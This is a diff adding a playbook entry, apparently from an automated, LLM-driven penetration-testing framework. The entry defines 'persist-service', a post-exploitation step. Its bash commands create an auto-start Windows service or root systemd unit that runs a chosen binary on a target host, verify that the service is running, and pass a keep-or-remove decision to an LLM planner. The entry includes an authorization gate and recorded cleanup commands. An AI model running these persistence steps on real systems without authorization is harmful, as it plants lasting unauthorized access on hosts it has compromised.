@@ -1,0 +1,92 @@
+id: persist-service
+match:
+  goal_type: [post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Service persistence on authorized {host}: creates a Windows service or, on a root Linux foothold, a systemd unit named forge-{task_id} that runs {service_bin}, prints one machine-readable inverse_json record per created service, and verifies the service state. persist-restore and ticket-31 cleanup replay the recorded inverses. The guard skips cleanly when sc.exe, powershell and systemctl are all absent; output is masked and nothing is downloaded."
+vars: [service_bin]
+noise: 4
+entry: low-priv-creds
+produces:
+  - persistence
+reversible: true
+preconditions:
+  - target-authorization-confirmed
+  - code-exec
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        for b in bash sc.exe powershell systemctl timeout; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v sc.exe >/dev/null 2>&1 && ! command -v powershell >/dev/null 2>&1 && ! command -v systemctl >/dev/null 2>&1; then
+          echo "skip=persist-service missing=sc.exe,powershell,systemctl"
+          exit 0
+        fi
+      guard_tools: "bash sc.exe powershell systemctl timeout"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        name="forge-{task_id}"
+        if command -v sc.exe >/dev/null 2>&1; then
+          printf '%s\n' 'inverse_json={"action":"sc.exe create forge-{task_id} binPath= {service_bin}","inverse":"sc.exe delete forge-{task_id}","target":"forge-{task_id}"}'
+          out=$(timeout 30 sc.exe create "$name" binPath= "{service_bin}" start= auto 2>&1)
+          printf '%s\n' "$out" | mask_secret | head -n 5
+          timeout 20 sc.exe start "$name" >/dev/null 2>&1 || true
+          echo "service=created name=$name"
+          exit 0
+        fi
+        if command -v systemctl >/dev/null 2>&1 && [ "$(id -u 2>/dev/null || echo 1)" = "0" ]; then
+          printf '%s\n' 'inverse_json={"action":"systemctl enable --now forge-{task_id}.service","inverse":"systemctl disable --now forge-{task_id}.service && rm -f /etc/systemd/system/forge-{task_id}.service && systemctl daemon-reload","target":"forge-{task_id}.service"}'
+          unit="/etc/systemd/system/$name.service"
+          printf '[Unit]\nDescription=forge %s\n[Service]\nExecStart=%s\nRestart=on-failure\n[Install]\nWantedBy=multi-user.target\n' "{task_id}" "{service_bin}" > "$unit" 2>/dev/null
+          systemctl daemon-reload >/dev/null 2>&1 || true
+          timeout 20 systemctl enable --now "$name.service" >/dev/null 2>&1 || true
+          echo "service=created name=$name unit=$unit"
+          exit 0
+        fi
+        echo "service_manager=absent service=skipped"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        name="forge-{task_id}"
+        if command -v sc.exe >/dev/null 2>&1 && timeout 15 sc.exe query "$name" >/dev/null 2>&1; then
+          echo "service_verify=active name=$name"
+        elif command -v systemctl >/dev/null 2>&1 && timeout 15 systemctl is-active --quiet "$name.service" 2>/dev/null; then
+          echo "service_verify=active name=$name"
+        else
+          echo "service_verify=absent name=$name"
+        fi
+        echo "service_inverse=ready remove $name and reload the service manager"
+    needs_llm: false
+    timeout_seconds: 25
+    continue_on_error: false
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Decide whether the forge-{task_id} service on {host} stays or is restored now. Keep the recorded inverse as the exact cleanup pair, never install a second service for the same objective, and prefer restoring when the foothold already gives equivalent access.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
